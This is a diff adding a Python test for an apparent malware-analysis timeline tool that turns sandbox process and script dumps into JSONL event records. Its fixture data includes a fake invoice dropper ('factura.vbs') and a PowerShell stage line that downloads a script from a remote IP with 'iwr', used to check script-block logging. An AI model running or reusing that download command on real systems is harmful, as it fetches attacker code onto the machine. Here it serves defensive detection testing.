@@ -68,3 +68,12 @@ def test_timeline_endpoint(monkeypatch) -> None:
     rec = json.loads(r.text.splitlines()[0])
     assert rec["EventID"] == 1 and rec["CommandLine"] == "cmd /c start factura.exe" and rec["Tool"] == "evaluator"
     assert c.get(f"{prefix}/runs/case1/r1/trace").json()["timeline"][0]["EventID"] == 1   # an old trace gets one
+
+
+def test_jsonl_carries_the_sample_and_script_text() -> None:
+    ev = timeline.build({"processes": [{"op": "process_create", "i": 1, "command_line": "cmd /c start factura.exe"}],
+                         "dumps": [{"name": "1a2b3c4d_stage.ps1", "source": "code the script builds and runs"}]})
+    out = [json.loads(x) for x in timeline.jsonl(ev, "r1", "", "evaluator", image="factura.vbs",
+                                                 scripts={"1a2b3c4d_stage.ps1": "iwr http://198.51.100.23/a.ps1"}).splitlines()]
+    assert all(r["Image"] == "factura.vbs" for r in out)
+    assert next(r for r in out if r["EventID"] == 4104)["ScriptBlockText"] == "iwr http://198.51.100.23/a.ps1"
